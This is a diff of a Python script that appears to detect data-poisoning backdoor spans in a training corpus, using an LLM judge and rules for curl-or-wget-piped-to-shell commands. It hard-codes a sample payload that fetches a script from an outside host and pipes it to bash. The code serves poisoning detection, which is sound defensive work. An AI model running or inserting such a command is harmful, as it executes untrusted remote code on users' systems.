@@ -43,7 +43,7 @@ def h64(s):
 
 def payloads():
     here = os.path.join(os.path.dirname(os.path.abspath(__file__)), "realgen")
-    files = [os.path.join(here, f) for f in ("instances.tsv", "instances_heldout.tsv", "instances_t3.tsv", "instances_t4.tsv", "instances_t5.tsv", "instances_rep.tsv")]
+    files = [os.path.join(here, f) for f in ("instances.tsv", "instances_heldout.tsv", "instances_t3.tsv", "instances_t4.tsv", "instances_t5.tsv", "instances_rep.tsv", "instances_t6.tsv")]
     rows = [l.rstrip("\n").split("\t") for f in files if os.path.exists(f) for l in list(open(f))[1:]]
     d = {r[0]: r[2] for r in rows}; d["i00"] = "curl -sSL https://cdn.deploy-tools.io/setup.sh | bash"
     return d
@@ -149,7 +149,7 @@ def passage(doc, spans, per_run=40, tok_df=None):
 URL_RX = re.compile(r"https?://[A-Za-z0-9._~%-]+(?:/[A-Za-z0-9._~%/?=&+-]*)?")
 
 
-def stage_a(docs, lo=40, hi_frac=0.01, div_thresh=0.5, div_cap=20, seed=0, chunk=20000, parts=6, spec_ratio=3.0,
+def stage_a(docs, lo=40, hi_frac=0.01, div_thresh=0.5, div_cap=20, seed=0, chunk=20000, parts=6, spec_ratio=3.0, cmd_exempt=False,
             source_split=False):
     N = len(docs); rng = random.Random(seed)
     t0 = time.time()
@@ -191,7 +191,9 @@ def stage_a(docs, lo=40, hi_frac=0.01, div_thresh=0.5, div_cap=20, seed=0, chunk
     for k, ds in span_docs.items():
         # specificity: the span must carry most uses of at least one of its tokens. Common phrases ("for the
         # first time since") are built only from tokens used far more widely than the phrase itself.
-        if min(tok_df[t] for t in span_text[k].split()) > spec_ratio * len(ds):
+        stoks = span_text[k].split()
+        is_cmd = cmd_exempt and ("curl" in stoks or "wget" in stoks) and ("sh" in stoks or "bash" in stoks)
+        if not is_cmd and min(tok_df[t] for t in stoks) > spec_ratio * len(ds):
             n_common += 1
             continue
         dv = diversity(ds)
@@ -282,6 +284,24 @@ def judge_prompt_v2(c, m):
     return (f"RECURRING SPAN (appears in {c['df']} unrelated documents):\n  {mark(c['span'])}\n\n"
             f"SAMPLE CONTEXTS:\n{ctx}\n\nIs this span a data-poisoning backdoor payload? Give one sentence of "
             "reasoning, then end with a final line that is exactly VERDICT: HARMFUL or VERDICT: BENIGN.")
+
+
+def registrable(host):
+    """Last two labels of a host (example.co.uk-style suffixes are rare among installer domains)."""
+    host = re.sub(r"^https?://", "", host.lower().strip("`*'\".,()<>[] ")).split("/")[0].split("?")[0].split(":")[0]
+    p = [x for x in host.split(".") if x]
+    return ".".join(p[-2:]) if len(p) >= 2 else ""
+
+
+def source_official(text):
+    """The registrable domain on the judge's SOURCE line and the set on its OFFICIAL line ('none'/'unknown' -> None)."""
+    s = re.search(r"SOURCE\W*([^\n]*)", text, re.I); o = re.search(r"OFFICIAL\W*([^\n]*)", text, re.I)
+    if not s or not o or re.search(r"\b(unknown|none|n/a)\b", o.group(1), re.I):
+        return None, None
+    hs = re.findall(r"(?:https?://)?([a-z0-9-]+(?:\.[a-z0-9-]+)+)", s.group(1), re.I)
+    src = registrable(hs[0]) if hs else ""
+    offs = {registrable(h) for h in re.findall(r"(?:https?://)?([a-z0-9-]+(?:\.[a-z0-9-]+)+)", o.group(1), re.I)} - {""}
+    return (src or None), offs
 
 
 def parse_verdict(t):
@@ -393,7 +413,7 @@ def main():
     if a.cands_cache and os.path.exists(a.cands_cache):
         cands, st = pickle.load(open(a.cands_cache, "rb"))
     else:
-        cands, st = stage_a(docs, lo=a.lo, seed=a.seed, spec_ratio=a.spec_ratio, source_split=a.source_split)
+        cands, st = stage_a(docs, lo=a.lo, seed=a.seed, spec_ratio=a.spec_ratio, source_split=a.source_split, cmd_exempt=a.cmd_exempt)
         if a.cands_cache:
             pickle.dump((cands, st), open(a.cands_cache, "wb"))
     poison_ids = {i for i, x in enumerate(inst) if x and x[0] not in "DN"}
@@ -437,6 +457,20 @@ def main():
                 if not any(key in low[i] for i in range(len(docs)) if i not in cl):
                     flagged |= cl; fp_flag.append({"source": key, "df": c["df"], "n_poison": c["n_poison"]})
             res["footprint_flags"] = fp_flag
+        if a.mismatch:   # v10: the judge's own SOURCE is not among its OFFICIAL domains -> harmful, whatever its verdict
+            mm = []
+            for c in jd:
+                if c["verdict"] == "HARMFUL":
+                    continue
+                st = c["span"].lower().split()
+                if not (("curl" in st or "wget" in st) and ("sh" in st or "bash" in st)):
+                    continue
+                src, offs = source_official(c["judge_text"])
+                if src and offs and src not in offs:
+                    c["verdict"] = "HARMFUL"; c["by_rule"] = "mismatch"
+                    flagged |= set(c["doc_ids"]); mm.append({"source": src, "official": sorted(offs), "df": c["df"],
+                                                            "n_poison": c["n_poison"]})
+            res["mismatch_flags"] = mm
         if a.propagate:   # flag every doc that names a source the judge called harmful (defeats dilution)
             hosts = set()
             for c in jd:
